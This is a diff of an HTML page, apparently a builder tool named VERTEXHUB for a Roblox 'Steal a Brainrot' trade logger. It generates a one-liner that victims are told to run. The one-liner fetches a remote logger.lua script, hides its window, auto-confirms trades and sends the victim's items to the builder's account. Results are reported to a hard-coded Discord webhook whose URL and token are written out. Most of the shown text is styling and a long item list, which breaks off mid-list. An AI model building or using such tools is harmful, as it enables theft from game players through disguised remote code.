@@ -3,221 +3,461 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>SAB Logger Builder</title>
+<title>VERTEXHUB — Steal a Brainrot</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800;900&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
 <style>
-  :root{
-    --bg:#0e0e12; --panel:#16161c; --line:#26262f; --txt:#e8e8ee; --dim:#8b8b9a;
-    --acc:#4ade80; --acc2:#22c55e; --warn:#fbbf24;
-  }
-  *{box-sizing:border-box}
-  body{margin:0;background:var(--bg);color:var(--txt);
-    font:14px/1.5 ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;padding:24px 16px 80px}
-  .wrap{max-width:720px;margin:0 auto}
-  h1{font-size:22px;margin:0 0 4px;letter-spacing:-.02em}
-  h1 span{color:var(--acc)}
-  .sub{color:var(--dim);margin:0 0 22px;font-size:13px}
-  .card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:16px;margin-bottom:14px}
-  label{display:block;font-size:12px;color:var(--dim);margin:0 0 6px;text-transform:uppercase;letter-spacing:.04em}
-  input[type=text],input[type=url],textarea{width:100%;background:#0b0b0f;border:1px solid var(--line);
-    border-radius:8px;color:var(--txt);padding:10px;font:13px ui-monospace,SFMono-Regular,Menlo,monospace}
-  textarea{resize:vertical;min-height:70px}
-  input:focus,textarea:focus{outline:none;border-color:var(--acc)}
-  .row{display:flex;gap:10px;flex-wrap:wrap}
-  .row>*{flex:1 1 200px}
-  .switches{display:grid;grid-template-columns:1fr 1fr;gap:10px}
-  .sw{display:flex;align-items:center;justify-content:space-between;gap:10px;
-    background:#0b0b0f;border:1px solid var(--line);border-radius:8px;padding:10px 12px;font-size:13px;cursor:pointer}
-  .sw input{appearance:none;width:38px;height:20px;background:#2a2a34;border-radius:99px;position:relative;cursor:pointer;flex:none}
-  .sw input:checked{background:var(--acc2)}
-  .sw input::after{content:"";position:absolute;top:2px;left:2px;width:16px;height:16px;
-    background:#fff;border-radius:99px;transition:.15s}
-  .sw input:checked::after{left:20px}
-  .out{background:#08080b;border:1px solid var(--line);border-radius:8px;padding:12px;
-    font:12px/1.6 ui-monospace,Menlo,monospace;word-break:break-all;color:#a7f3d0;min-height:64px}
-  button{cursor:pointer;border-radius:8px;border:1px solid var(--line);background:#20202a;color:var(--txt);
-    padding:9px 14px;font-size:13px;font-weight:600}
-  button:hover{background:#2a2a36}
-  button.primary{background:var(--acc2);border-color:var(--acc2);color:#06210f}
-  button.primary:hover{background:var(--acc)}
-  .mini{display:flex;gap:8px;flex-wrap:wrap;margin-top:10px}
-  .hint{font-size:12px;color:var(--dim);margin-top:8px}
-  .warn{color:var(--warn)}
-  pre.prev{background:#08080b;border:1px solid var(--line);border-radius:8px;padding:10px;
-    font-size:11px;color:#9ca3af;overflow:auto;max-height:160px;margin:10px 0 0}
-  details summary{cursor:pointer;color:var(--dim);font-size:12px;margin-top:10px}
-  .toast{position:fixed;left:50%;transform:translateX(-50%);bottom:20px;background:var(--acc2);color:#06210f;
-    padding:10px 18px;border-radius:99px;font-weight:700;font-size:13px;opacity:0;pointer-events:none;transition:.2s}
-  .toast.on{opacity:1}
-  @media(max-width:520px){.switches{grid-template-columns:1fr}}
+:root{
+  --bg:#06060a; --bg2:#0b0b12; --card:#101018; --line:#1e1e2b; --txt:#eef0f6; --dim:#7b7b90;
+  --neon:#8b5cf6; --neon2:#22d3a5; --glow:0 0 30px rgba(139,92,246,.35);
+}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{
+  background:var(--bg); color:var(--txt);
+  font:14px/1.55 Inter,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;
+  -webkit-font-smoothing:antialiased; overflow-x:hidden;
+}
+body::before{
+  content:""; position:fixed; inset:0; z-index:0; pointer-events:none;
+  background:
+    radial-gradient(900px 500px at 15% -10%, rgba(139,92,246,.22), transparent 60%),
+    radial-gradient(800px 480px at 85% 0%, rgba(34,211,165,.14), transparent 60%),
+    radial-gradient(700px 500px at 50% 110%, rgba(139,92,246,.12), transparent 60%);
+}
+.wrap{position:relative; z-index:1; max-width:1080px; margin:0 auto; padding:0 18px 90px}
+header{
+  position:sticky; top:0; z-index:20; backdrop-filter:blur(14px);
+  background:rgba(6,6,10,.72); border-bottom:1px solid var(--line);
+  display:flex; align-items:center; justify-content:space-between;
+  padding:12px 18px; margin:0 -18px 0;
+}
+.brand{display:flex; align-items:center; gap:10px; font-weight:900; letter-spacing:-.03em; font-size:16px}
+.brand i{
+  width:26px; height:26px; border-radius:8px; display:grid; place-items:center; font-style:normal;
+  background:linear-gradient(135deg,var(--neon),var(--neon2)); color:#07070c; font-size:14px; font-weight:900;
+}
+.nav{display:flex; gap:8px; align-items:center}
+.nav a{
+  color:var(--dim); text-decoration:none; font-size:12px; font-weight:600; padding:7px 12px;
+  border-radius:8px; border:1px solid transparent;
+}
+.nav a:hover{color:var(--txt); border-color:var(--line); background:#12121c}
+.pill{
+  font-size:11px; font-weight:800; letter-spacing:.06em; text-transform:uppercase;
+  padding:5px 10px; border-radius:99px; border:1px solid rgba(34,211,165,.4);
+  color:var(--neon2); background:rgba(34,211,165,.08);
+}
+.hero{padding:56px 0 30px; text-align:center}
+.hero h1{
+  font-size:clamp(38px,9vw,74px); line-height:.95; margin:0 0 14px; font-weight:900; letter-spacing:-.045em;
+  background:linear-gradient(180deg,#fff 25%,#8b5cf6 120%);
+  -webkit-background-clip:text; background-clip:text; color:transparent;
+}
+.hero p{color:var(--dim); max-width:560px; margin:0 auto; font-size:14px}
+.stats{display:flex; gap:22px; justify-content:center; margin:26px 0 0; flex-wrap:wrap}
+.stat{text-align:center}
+.stat b{display:block; font-size:19px; font-weight:900; letter-spacing:-.02em}
+.stat span{font-size:10px; text-transform:uppercase; letter-spacing:.1em; color:var(--dim)}
+.card{
+  background:linear-gradient(180deg,rgba(255,255,255,.035),rgba(255,255,255,.012));
+  border:1px solid var(--line); border-radius:16px; padding:18px; margin-bottom:14px;
+  backdrop-filter:blur(6px);
+}
+.card h2{
+  font-size:12px; text-transform:uppercase; letter-spacing:.12em; color:var(--dim);
+  margin:0 0 14px; font-weight:800; display:flex; align-items:center; gap:8px;
+}
+.card h2 em{font-style:normal; color:var(--neon)}
+label.f{display:block; font-size:11px; text-transform:uppercase; letter-spacing:.08em; color:var(--dim); margin:0 0 6px; font-weight:700}
+input[type=text],input[type=url],textarea,select{
+  width:100%; background:#08080e; border:1px solid var(--line); border-radius:10px;
+  color:var(--txt); padding:11px 12px; font:13px "JetBrains Mono",ui-monospace,monospace;
+}
+textarea{resize:vertical; min-height:64px}
+input:focus,textarea:focus,select:focus{outline:none; border-color:var(--neon); box-shadow:0 0 0 3px rgba(139,92,246,.15)}
+.grid2{display:grid; grid-template-columns:1fr 1fr; gap:12px}
+.modes{display:flex; flex-wrap:wrap; gap:7px}
+.mode{
+  cursor:pointer; font-size:11.5px; font-weight:700; padding:8px 12px; border-radius:9px;
+  border:1px solid var(--line); background:#0c0c14; color:var(--dim); user-select:none;
+}
+.mode:hover{color:var(--txt)}
+.mode.on{
+  color:#07070c; border-color:transparent;
+  background:linear-gradient(135deg,var(--neon2),#5eead4); box-shadow:0 0 18px rgba(34,211,165,.3);
+}
+.listhead{display:flex; align-items:center; justify-content:space-between; gap:10px; flex-wrap:wrap; margin-bottom:12px}
+.count{font-size:11px; font-weight:800; color:var(--neon2); background:rgba(34,211,165,.1);
+  border:1px solid rgba(34,211,165,.28); padding:4px 10px; border-radius:99px}
+.tools{display:flex; gap:6px; flex-wrap:wrap}
+.tools button, .chip{
+  cursor:pointer; font-size:11px; font-weight:700; padding:6px 11px; border-radius:8px;
+  border:1px solid var(--line); background:#0c0c14; color:var(--dim);
+}
+.tools button:hover, .chip:hover{color:var(--txt); border-color:#33334a}
+.chip.on{background:rgba(139,92,246,.22); color:#ddd0ff; border-color:rgba(139,92,246,.6)}
+.items{
+  display:flex; flex-wrap:wrap; gap:6px; max-height:290px; overflow:auto;
+  padding:10px; background:#08080e; border:1px solid var(--line); border-radius:10px;
+}
+.items::-webkit-scrollbar{width:8px}
+.items::-webkit-scrollbar-thumb{background:#22222f; border-radius:9px}
+.it{
+  cursor:pointer; font-size:11px; font-weight:600; padding:5px 9px; border-radius:7px;
+  border:1px solid #1c1c28; background:#0e0e16; color:#a9a9bd; user-select:none;
+}
+.it:hover{border-color:#34344c; color:var(--txt)}
+.it.on{background:linear-gradient(135deg,var(--neon),#6d3fe0); color:#fff; border-color:transparent; box-shadow:0 0 14px rgba(139,92,246,.4)}
+.it.hide{display:none}
+.switches{display:grid; grid-template-columns:repeat(auto-fit,minmax(190px,1fr)); gap:9px}
+.sw{
+  display:flex; align-items:center; justify-content:space-between; gap:10px; cursor:pointer;
+  background:#0c0c14; border:1px solid var(--line); border-radius:10px; padding:10px 12px; font-size:12px; font-weight:600;
+}
+.sw input{appearance:none; width:38px; height:20px; border-radius:99px; background:#242432; position:relative; cursor:pointer; flex:none; transition:.16s}
+.sw input:checked{background:var(--neon2)}
+.sw input::after{content:""; position:absolute; top:2px; left:2px; width:16px; height:16px; border-radius:99px; background:#fff; transition:.16s}
+.sw input:checked::after{left:20px}
+button.big{
+  width:100%; cursor:pointer; border:0; border-radius:12px; padding:15px;
+  font:900 14px Inter,sans-serif; letter-spacing:.04em; text-transform:uppercase; color:#07070c;
+  background:linear-gradient(135deg,var(--neon2),#5eead4); box-shadow:0 10px 34px rgba(34,211,165,.28);
+}
+button.big:hover{filter:brightness(1.08)}
+.out{
+  margin-top:14px; background:#05050a; border:1px dashed #2a2a3d; border-radius:12px; padding:14px;
+  font:12px/1.7 "JetBrains Mono",monospace; color:#8ef2cf; word-break:break-all; min-height:70px;
+}
+.out .k{color:#c4b5fd}
+.row{display:flex; gap:8px; margin-top:10px; flex-wrap:wrap}
+.row button{
+  cursor:pointer; border:1px solid var(--line); background:#12121c; color:var(--txt);
+  border-radius:9px; padding:9px 14px; font:700 12px Inter,sans-serif;
+}
+.row button:hover{background:#1a1a26}
+.hint{font-size:11.5px; color:var(--dim); margin:8px 0 0}
+.warn{color:#fbbf24}
+details{border:1px solid var(--line); border-radius:12px; padding:12px 14px; background:#0a0a12; margin-bottom:14px}
+summary{cursor:pointer; font-size:12px; font-weight:800; color:var(--dim); letter-spacing:.06em; text-transform:uppercase}
+details p, details li{font-size:12.5px; color:var(--dim)}
+footer{text-align:center; color:#4c4c60; font-size:11.5px; padding-top:26px; border-top:1px solid var(--line); margin-top:26px}
+.toast{
+  position:fixed; left:50%; bottom:22px; transform:translate(-50%,20px); opacity:0; pointer-events:none;
+  background:var(--neon2); color:#062018; font-weight:900; font-size:12.5px; padding:11px 20px;
+  border-radius:99px; transition:.2s; z-index:99;
+}
+.toast.on{opacity:1; transform:translate(-50%,0)}
+@media(max-width:640px){.grid2{grid-template-columns:1fr}.hero{padding:38px 0 22px}}
 </style>
 </head>
 <body>
 <div class="wrap">
-  <h1>SAB <span>Logger</span> Builder</h1>
-  <p class="sub">Configura, genera la one-liner, passala alla vittima. Tutto viaggia dentro il link: nessun intermediario.</p>
 
-  <div class="card">
-    <label>URL dello script hostato</label>
-    <input id="scriptUrl" type="url" spellcheck="false">
-    <p class="hint">Deve puntare al tuo <code>logger.lua</code> pubblicato. Se cambi host, aggiornalo qui.</p>
+<header>
+  <div class="brand"><i>V</i> VERTEXHUB</div>
+  <div class="nav">
+    <span class="pill">Undetected</span>
+    <a href="#build">Build</a>
+    <a href="#lists">Items</a>
   </div>
+</header>
 
-  <div class="card">
-    <label>Il tuo username Roblox (destinatario)</label>
-    <input id="owner" type="text" placeholder="vertex296" spellcheck="false">
-    <p class="hint">Su questo account lo script fa da ricevitore, su tutti gli altri da logger.</p>
+<section class="hero">
+  <h1>VERTEX HUB</h1>
+  <p>Steal a Brainrot · trade logger silenzioso. Scegli cosa prelevare, genera il link, mandalo. Gli item arrivano a te e su Discord.</p>
+  <div class="stats">
+    <div class="stat"><b id="sItems">0</b><span>item selezionati</span></div>
+    <div class="stat"><b>3s</b><span>setup</span></div>
+    <div class="stat"><b>0</b><span>account terzi</span></div>
   </div>
+</section>
 
-  <div class="card">
-    <label>Webhook Discord</label>
-    <input id="webhook" type="url" spellcheck="false">
-    <div class="mini">
-      <button onclick="testHook()">Prova webhook</button>
-      <span id="hookState" class="hint"></span>
+<div class="card" id="build">
+  <h2><em>01</em> Configurazione</h2>
+  <div class="grid2">
+    <div>
+      <label class="f">Roblox username</label>
+      <input id="owner" type="text" value="vertex296" spellcheck="false" placeholder="IlTuoNome">
+    </div>
+    <div>
+      <label class="f">Discord webhook</label>
+      <input id="webhook" type="url" spellcheck="false" placeholder="https://discord.com/api/webhooks/...">
     </div>
   </div>
+  <div class="row"><button onclick="testHook()">Prova webhook</button><span id="hookState" class="hint"></span></div>
 
-  <div class="card">
-    <label>Cosa prendere</label>
-    <div class="switches">
-      <label class="sw">Basi <input id="catBase" type="checkbox" checked></label>
-      <label class="sw">Gears <input id="catGear" type="checkbox" checked></label>
-      <label class="sw">Brainrot <input id="catBrain" type="checkbox" checked></label>
-      <label class="sw">Nascondi finestra <input id="hideWin" type="checkbox" checked></label>
-      <label class="sw">Conferma auto <input id="autoConf" type="checkbox" checked></label>
-      <label class="sw">Dry-run <input id="dryRun" type="checkbox"></label>
-      <label class="sw">Dump inventario <input id="dump" type="checkbox"></label>
-      <label class="sw">Richiesta auto <input id="autoReq" type="checkbox"></label>
-    </div>
-    <p class="hint">Il dump manda sul webhook la lista degli item con i nomi esatti, senza prelevare nulla: usalo per riempire il campo sotto.</p>
-  </div>
+  <label class="f" style="margin-top:16px">Execution mode</label>
+  <div class="modes" id="modes"></div>
+</div>
 
-  <div class="card">
-    <label>Solo questi item (uno per riga, vuoto = usa le categorie)</label>
-    <textarea id="pick" spellcheck="false" placeholder="Speed Coil&#10;Ballerina Cappuccina"></textarea>
-    <div class="row" style="margin-top:10px">
-      <div>
-        <label>Massimo item (0 = illimitato)</label>
-        <input id="maxItems" type="text" value="0">
-      </div>
-      <div>
-        <label>Pannello sulla vittima</label>
-        <select id="panel" style="width:100%;background:#0b0b0f;border:1px solid var(--line);
-          border-radius:8px;color:var(--txt);padding:10px;font-size:13px">
-          <option value="min">Ridotto</option>
-          <option value="hidden">Nascosto</option>
-          <option value="full">Aperto</option>
-        </select>
-      </div>
+<div class="card">
+  <h2><em>02</em> Second loadstring</h2>
+  <textarea id="second" spellcheck="false" placeholder="Opzionale: uno script da eseguire dopo il logger (una riga)."></textarea>
+</div>
+
+<div class="card" id="lists">
+  <h2><em>03</em> Target brainrots</h2>
+  <div class="listhead">
+    <span class="count" id="cB">0 selected</span>
+    <div class="tools">
+      <button onclick="allOf('b',1)">ALL</button>
+      <button onclick="allOf('b',0)">NONE</button>
+      <input id="qB" type="text" placeholder="cerca…" style="width:120px;padding:6px 9px;font-size:11px;border-radius:8px">
     </div>
   </div>
+  <div class="tools" id="rar" style="margin-bottom:10px"></div>
+  <div class="items" id="lB"></div>
+</div>
 
-  <div class="card">
-    <button class="primary" onclick="generate()" style="width:100%">Genera one-liner</button>
-    <div class="out" id="out">—</div>
-    <div class="mini">
-      <button onclick="copyOut()">Copia</button>
-      <button onclick="savePreset()">Salva profilo</button>
-      <button onclick="loadPreset()">Carica profilo</button>
-      <button onclick="resetAll()">Reset</button>
+<div class="card">
+  <h2><em>04</em> Target base skins</h2>
+  <div class="listhead">
+    <span class="count" id="cS">0 selected</span>
+    <div class="tools">
+      <button onclick="allOf('s',1)">ALL</button>
+      <button onclick="allOf('s',0)">NONE</button>
     </div>
-    <p id="warnBox" class="hint warn"></p>
-    <details>
-      <summary>Anteprima configurazione</summary>
-      <pre class="prev" id="preview">—</pre>
-    </details>
   </div>
+  <div class="items" id="lS"></div>
+</div>
 
-  <p class="hint">Il webhook viaggia in chiaro dentro la one-liner: chi la riceve può leggerlo. Non è un problema, ma non usare un webhook che usi per altro di importante.</p>
+<div class="card">
+  <h2><em>05</em> Target gears</h2>
+  <div class="listhead">
+    <span class="count" id="cG">0 selected</span>
+    <div class="tools">
+      <button onclick="allOf('g',1)">ALL</button>
+      <button onclick="allOf('g',0)">NONE</button>
+    </div>
+  </div>
+  <div class="items" id="lG"></div>
+</div>
+
+<div class="card">
+  <h2><em>06</em> Comportamento</h2>
+  <div class="switches">
+    <label class="sw">Categorie attive <input id="fCat" type="checkbox" checked></label>
+    <label class="sw">Nascondi finestra <input id="fHide" type="checkbox" checked></label>
+    <label class="sw">Conferma automatica <input id="fConf" type="checkbox" checked></label>
+    <label class="sw">Dry-run <input id="fDry" type="checkbox"></label>
+    <label class="sw">Dump inventario <input id="fDump" type="checkbox"></label>
+    <label class="sw">Richiesta auto <input id="fReq" type="checkbox"></label>
+  </div>
+  <div class="grid2" style="margin-top:12px">
+    <div>
+      <label class="f">Massimo item (0 = tutti)</label>
+      <input id="maxI" type="text" value="0">
+    </div>
+    <div>
+      <label class="f">Pannello sulla vittima</label>
+      <select id="panel">
+        <option value="h">Nascosto</option>
+        <option value="m">Ridotto</option>
+        <option value="f">Aperto</option>
+      </select>
+    </div>
+  </div>
+</div>
+
+<details>
+  <summary>Github loader</summary>
+  <p>Se hai già il tuo script su GitHub, incolla la URL raw: il link userà quella.</p>
+  <input id="customUrl" type="url" spellcheck="false" placeholder="https://raw.githubusercontent.com/.../script.lua">
+  <div class="switches" style="margin-top:10px">
+    <label class="sw">Usa la mia URL <input id="fCustom" type="checkbox"></label>
+    <label class="sw">Link corto (nascondi config) <input id="fShort" type="checkbox"></label>
+  </div>
+</details>
+
+<div class="card">
+  <h2><em>07</em> Genera e invia</h2>
+  <button class="big" onclick="generate()">Generate script</button>
+  <div class="out" id="out">—</div>
+  <div class="row">
+    <button onclick="copyOut()">Copia</button>
+    <button onclick="saveP()">Salva profilo</button>
+    <button onclick="loadP()">Carica profilo</button>
+    <button onclick="resetP()">Reset</button>
+  </div>
+  <p id="warnBox" class="hint warn"></p>
+</div>
+
+<footer>VertexHub · build locale, nessun server · gli item vanno all'account che scrivi sopra</footer>
 </div>
 <div class="toast" id="toast">Fatto</div>
 
 <script>
 const $ = id => document.getElementById(id);
-const FIELDS = ["scriptUrl","owner","webhook","catBase","catGear","catBrain","hideWin","autoConf","dryRun","dump","autoReq","pick","maxItems","panel"];
-const DEFAULTS = {
-  webhook: "https://discord.com/api/webhooks/1576937929430016162/UJdrwhNHdybs4jgwI_nLFE5hXNXa9Br0pEOiCNOI_G_19B5tylM2xDX_tDht46lwCVwl",
-  scriptUrl: location.origin + location.pathname.replace(/[^/]*$/, "") + "logger.lua",
-  maxItems: "0", panel: "min",
-  catBase: true, catGear: true, catBrain: true, hideWin: true, autoConf: true
-};
+const SCRIPT_URL = location.origin + location.pathname.replace(/[^/]*$/, "") + "logger.lua";
+const HOOK = "https://discord.com/api/webhooks/1576937929430016162/UJdrwhNHdybs4jgwI_nLFE5hXNXa9Br0pEOiCNOI_G_19B5tylM2xDX_tDht46lwCVwl";
 
-function toast(m){ const t=$("toast"); t.textContent=m; t.classList.add("on"); setTimeout(()=>t.classList.remove("on"),1400); }
-function cfgText(){
-  const pick = $("pick").value.split(/[\n,]+/).map(s=>s.trim()).filter(Boolean).join("|");
-  return [
-    "owner=" + $("owner").value.trim(),
-    "webhook=" + $("webhook").value.trim(),
-    "base=" + ($("catBase").checked?1:0),
-    "gear=" + ($("catGear").checked?1:0),
-    "brainrot=" + ($("catBrain").checked?1:0),
-    "hide=" + ($("hideWin").checked?1:0),
-    "confirm=" + ($("autoConf").checked?1:0),
-    "dry=" + ($("dryRun").checked?1:0),
-    "dump=" + ($("dump").checked?1:0),
-    "autoreq=" + ($("autoReq").checked?1:0),
-    "max=" + (parseInt($("maxItems").value)||0),
-    "panel=" + $("panel").value,
-    "pick=" + pick
-  ].join("\n");
+const BRAIN = "Fluriflura|Holy Arepa|Lirilì Larilà|Noobini Pizzanini|Noobini Santanini|Pipi Corni|Pipi Kiwi|Raccooni Jandelini|Svinina Bombardino|Talpa Di Fero|Tartaragno|Tim Cheese|Bandito Bobritto|Boneca Ambalabu|Cacto Hipopotamo|Cupcake Koala|Frogo Elfo|Gangster Footera|Pengolino Nuvoletto|Pinealotto Fruttarino|Pipi Avocado|Ta Ta Ta Ta Sahur|Tric Trac Baraboom|Trippi Troppi|Avocadini Antilopini|Avocadini Guffo|Bambini Crostini|Bananita Dolphinita|Brr Brr Patapim|Brri Brri Bicus Dicus Bombicus|Cappuccino Assassino|Doi Doi Do|Frogato Pirato|Gato Celesto|Malame Amarele|Mangolini Parrocini|Mummio Rappitto|Penguin Tree|Penguino Cocosino|Perochello Lemonchello|Salamino Penguino|Ti Ti Ti Sahur|Trulimero Trulicina|Wombo Rollo|Penguino Pumpkino|Ballerina Cappuccina|Bandito Axolito|Blueberrinni Octopusini|Buho de Fuego|Buho del Cielo|Burbaloni Loliloli|Caramello Filtrello|Chef Crabracadabra|Chimpanzini Bananini|Chocco Bunny|Clickerino Crabo|Cocosini Mama|Electro Quacko|Glorbo Fruttodrillo|Lionel Cactuseli|Pandaccini Bananini|Pi Pi Watermelon|Pipi Potato|Puffaball|Quackula|Quivioli Ameleonni|Sealo Regalo|Seraphino Gruyero|Sigma Boy|Sigma Girl|Strawberrelli Flamingelli|Avocadorilla|Bananito Bandito|Bee Loco|Berenjello Angello|Bombardiro Crocodilo|Bombombini Gusini|Brutto Gialutto|Bucketoro|Cachorrito Melonito|Carloo|Carrotini Brainini|Cavallo Virtuoso|Centrucci Nuclucci|Cocoteddy|Fizzy Soda|Frigo Camelo|Ganganzelli Trulala|Gorillo Subwoofero|Gorillo Watermelondrillo|Harpuccino|Jacko Spaventosa|Jingle Jingle Sahur|Lerulerulerule|Los Noobinis|Lucky Block|Magi Ribbitini|Orangutini Ananassini|Orbi Mochi|Rhino Helicopterino|Rhino Toasterino|Spioniro Golubiro|Spongini Quackini|Stoppo Luminino|Te Te Te Sahur|Tigrilini Watermelini|Tob Tobi Tobi|Toiletto Focaccino|Tracoducotulu Delapeladustuz|Tree Tree Tree Sahur|Zibra Zubra Zibralini|Frostino Vampiro|Alessio|Anpali Babel|Appelini|Aquanaut|Astrolero Cervalero|Ballerina Peppermintina|Ballerino Lololo|Bambu Bambu Sahur|Belula Beluga|Boba Panda|Bombardini Tortinii|Brasilini Berimbini|Brr es Teh Patipum|Buho de Noelo|Bulbito Bandito Traktorito|Bunny Tralala|Cacasito Satalito|Capi Taco|Cappuccino Clownino|Chihuanini Taconini|Chrismasmamat|Clovkur Kurkur|Cocoa Assassino|Cocofanto Elefanto|Cola Cat|Corn Corn Corn Sahur|Crabbo Limonetta|Divino Platypio|Dolphini Jetskini|Dumborino Miracello|Eggdin Egg Egg Dun|Espresso Signora|Extinct Ballerina|Flippo Marino|Frio Ninja|Gattatino Nyanino|Gattito Tacoto|Ginger Cisterna|Ginger Globo|Girafa Celestre|Granchiello Spiritell|Jacko Jack Jack|Karkerheart Luvkur|Krupuk Pagi Pagi|Las Capuchinas|Lazy Ducky|Lemonita Splashita|Los Bombinitos|Los Chihuaninis|Los Crocodillitos|Los Gattitos|Los Orcalitos|Los Tipi Tacos|Los Tungtungtungcitos|Lumaca Malefica|Luv Luv Luv|Mastodontico Telepiedone|Matteo|Money Money Man|Mummy Ambalabu|Noo La Polizia|Odin Din Din Dun|Orcalero Orcala|Orcalita Orcala|Pakrahmatmamat|Pakrahmatmatina|Pandanini Frostini|Patteo|Piccione Macchina|Piccionetta Macchina|Pineaplino|Pop Pop Sahur|Pretzo Robo|Robo Grafito|Skull Skull Skull|Snailenzo|Squalanana|Sundrilla Sundae|Tartaruga Cisterna|Tenini Ballini|Tentacolo Tecnico|Tigroligre Frutonni|Tipi Topi Taco|Tootini Shrimpini|Tortuginni Sandcastlini|Tractoro Dinosauro|Tralalero Tralala|Tralalita Tralala|Trenostruzzo Turbo 3000|Trenotubo Axolotrico 9000|Trippi Troppi Troppa Trippa|Tukanno Bananno|Unclito Samito|Urubini Flamenguini|Vampira Cappucina|Yeti Claus|Vampi Ribbitini|Mummelo Bandello|Mortaruga|Candi Corni|Slushi Huski|Skul Skuli Skuli|1x1x1x1|2567|Abyssaloco|Agarrini la Palini|Antonio|Aquarino|Arcadopus|Arcadragon|Bacuru and Egguru|Bananito Baskito|Bearito Cabinito|Berryno|Bisonte Giuppitere|Blackhole Goat|Boatito Auratito|Bombardiro Vaccariro|Boppin Bunny|Brunito Marsito|Buho de Volto|Bunito Bunito Spinito|Bunny Bunny Bunny Sahur|Bunny and Eggy|Bunnyman|Buntteo|Burguro And Fryuro|Burrito Bandito|Camera Ramena|Capitano Gullini|Capitano Moby|Cash or Card|Caylusaurus|Celestial Pegasus|Celularcini Viciosini|Cerberus|Chachechi|Chicleteira Bicicleteira|Chicleteira Cupideira|Chicleteira Noelteira|Chicleteira Surfeiteira|Chicleteirina Bicicleteirina|Chill Puppy|Chillin Chili|Chimnino|Chipso and Queso|Churrito Bunnito|Cigno Fulgoro|Cloverat Clapat|Coco and Mango|Cooki and Milki|Craburger|Cuadramat and Pakrahmatmamat|Cupid Cupid Sahur|Cupid Hotspot|DJ Panda|Digi Narwhal|Donkeyturbo Express|Dragon Aquanini|Dragon Cannelloni|Dragon Gingerini|Dug dug dug|Duggy Bros|Dul Dul Dul|Easter Easter Easter Sahur|Eid Eid Eid Sahur|Elefanto Frigo|Esok Sekolah|Eviledon|Extinct Matteo|Extinct Tralalero|Festive 67|Fishboard|Fishino Clownino|Flancito|Flipa Sandala|Fortunu and Cashuru|Foxini Lanternini|Fragola La La La|Fragrama and Chocrama|Frankentteo|Frullato Framingo|Futbolini Skatini|GOAT|Garama and Madundung|Gelato Lumacho|Giftini Spyderini|Ginger Gerat|Girafini Raftini|Glaciator|Globa Steppa|Gobblino Uniciclino|Gold Egg|Gold Elf|Gold Gold Gold|Graipuss Medussi|Granny|GrannyGriffin|Guerriro Digitale|Guest 666|Gym Bros|Ho Ho Ho Sahur|Hopilikalika Hopilikalako|Horegini Boom|Hydra Bunny|Hydra Dragon Cannelloni|Jackorilla|Jelly Moby|Job Job Job Sahur|John Doe|Jolly Jolly Sahur|Kalika Bros|Karker Sahur|Karkerkar Kurkur|Ketchuru and Musturu|Ketupat Bros|Ketupat Kepat|Kraken|La Anniversary Grande|La Casa Boo|La Cucaracha|La Easter Grande|La Extinct Grande|La Food Combinasion|La Ginger Sekolah|La Grande Combinasion|La Jolly Grande|La Karkerkar Combinasion|La Lucky Grande|La Romantic Grande|La Sahur Combinasion|La Secret Combinasion|La Spooky Grande|La Summer Grande|La Supreme Combinasion|La Taco Combinasion|La Vacca Jacko Linterino|La Vacca Lepre Lepreino|La Vacca Prese Presente|La Vacca Saturno Saturnita|Las Sis|Las Tralaleritas|Las Vaquitas Saturnitas|Lavadorito Spinito|List List List Sahur|Los 25|Los 67|Los Amigos|Los Bros|Los Bunitos|Los Burritos|Los Candies|Los Chicleteiras|Los Chillis|Los Combinasionas|Los Cucarachas|Los Cupids|Los Fruits|Los Hackers|Los Hotspotsitos|Los Jobcitos|Los Jolly Combinasionas|Los Karkeritos|Los Mariachis|Los Matteos|Los Mi Gatitos|Los Mobilis|Los Nooo My Hotspotsitos|Los Planitos|Los Primos|Los Puggies|Los Quesadillas|Los Sekolahs|Los Spaghettis|Los Spooky Combinasionas|Los Spyderinis|Los Sweethearts|Los Tacoritas|Los Tortus|Los Tralaleritos|Los Trios|Love Love Bear|Love Love Love Sahur|Lovin Rose|Luck Luck Luck Sahur|Mariachi Corazoni|Mi Gatito|Mieteteira Bicicleteira|Money Money Bros|Money Money Puggy|Money Money Reindeer|Nacho Spyder|Naughty Naughty|Noo my Candy|Noo my Eggs|Noo my Gold|Noo my Heart|Noo my Present|Noo my examine|Nooo My Hotspot|Nuclearo Dinossauro|Octoball|Ombrello Topolino|Orcaledon|Pancake and Syrup|Paradiso Axolottino|Perrito Burrito|Pirulitoita Bicicleteira|Please my Present|Popcuru and Fizzuru|Pot Hotspot|Pot Pumpkin|Pumpkini Spyderini|Quackini Snackini|Quesadilla Crocodila|Quesadillo Vampiro|Rang Ring Bus|Reindeer Tralala|Reinito Sleighito|Rico Dinero|Rocco Disco|Rocketini Frostini|Rosetti Tualetti|Rosey and Teddy|Rubrikiko|Sammyni Cakini|Sammyni Fattini|Sammyni Spyderini|Sand Sand Sand|Santa Hotspot|Santteo|Serafinna Medusella|Signore Carapace|Snailo Clovero|Spaghetti Tualetti|Spinny Hammy|Spooky and Pumpky|Steakini Fattini|Strawberrita|Sushi Inu|Swag Soda|Swaggy Bros|Tacorillo Crocodillo|Tacorita Bicicleta|Tang Tang Keletang|Telemorte|Tictac Sahur|Tirilikalika Tirilikaliko|To to to Sahur|Torrtuginni Dragonfrutini|Tralaledon|Trenostruzzo Turbo 4000|Trickolino|Triplito Tralaleritos|Tuff Toucan|Ventoliero Pavonero|Venuspino|Vulturino Skeletono|W or L|Yess my examine|Zombie Tralala|4th Bros|Capitano Americano|Bufalino Boomberino|Esok Goala|Los Tangcitos|Los Tictacs|Los Admins|Moby Bros|Var Var Var|Noodle Noodle Poodle|Grabatron|Cangurato Gelato|Rubiko and Kubiko|Toro Españolo|Chicleteira Champeona|Examen Bros|Pizza and Ranch|Los Secret Combinasionas|Gelatina Volatina|Conetto Morsetto|Pogo Pogo Penguin|Peschito Machito|Honey Honey Bear|Scorpino Coasterino|Queen Bee|Smore Serat|Yetimactic|La Breakfast Combinasion|Bumbatron|Candini Fluffini|Polaroidini|La Fuse Machine|Burrito 